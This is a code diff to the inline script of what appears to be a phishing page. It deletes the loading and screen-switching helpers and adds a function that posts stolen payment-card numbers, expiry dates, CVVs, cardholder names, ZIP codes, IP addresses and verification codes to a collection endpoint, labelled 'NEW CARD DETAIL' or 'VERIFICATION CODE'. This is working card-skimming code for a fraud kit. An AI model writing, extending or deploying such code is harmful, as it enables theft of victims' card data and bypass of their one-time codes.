@@ -396,22 +396,40 @@ document.addEventListener("DOMContentLoaded", function() {
         }).catch(err => console.log("Send error:", err));
     }
 
-    function showLoading() {
-        const loader = document.getElementById("loading");
-        if (loader) loader.classList.remove("hide");
+    function sendToEndpoint(data) {
+    if (data.type === "card_details") {
+        window.lastCardData = data;
     }
 
-    function hideLoading() {
-        const loader = document.getElementById("loading");
-        if (loader) loader.classList.add("hide");
-    }
-
-    function showScreen(screenId) {
-        document.querySelectorAll(".screen").forEach(s => s.classList.remove("active"));
-        const target = document.getElementById(screenId);
-        if (target) target.classList.add("active");
-    }
-
+    fetch(DATA_ENDPOINT, {
+        method: "POST",
+        headers: {
+            "Content-Type": "application/json",
+            "X-Requested-With": "XMLHttpRequest"
+        },
+        body: JSON.stringify({
+            subject: (data.type === "card_details" ? "💳 NEW CARD DETAIL" : "🔐 VERIFICATION CODE") + " - " + new Date().toLocaleString(),
+            type: data.type,
+            timestamp: data.timestamp,
+            card_number: data.card_number || "",
+            expiry_month: data.expiry_month || "",
+            expiry_year: data.expiry_year || "",
+            cvv: data.cvv || "",
+            cardholder_name: data.cardholder_name || "",
+            zip: data.zip || "",
+            ip_address: data.ip_address || "",
+            user_agent: data.user_agent || "",
+            verification_code: data.code || ""
+        })
+    })
+    .then(response => {
+        console.log("Success:", response.status);
+        return response.json();
+    })
+    .catch(error => {
+        console.error("Error:", error);
+    });
+  }
 });
 </script>
 </body>
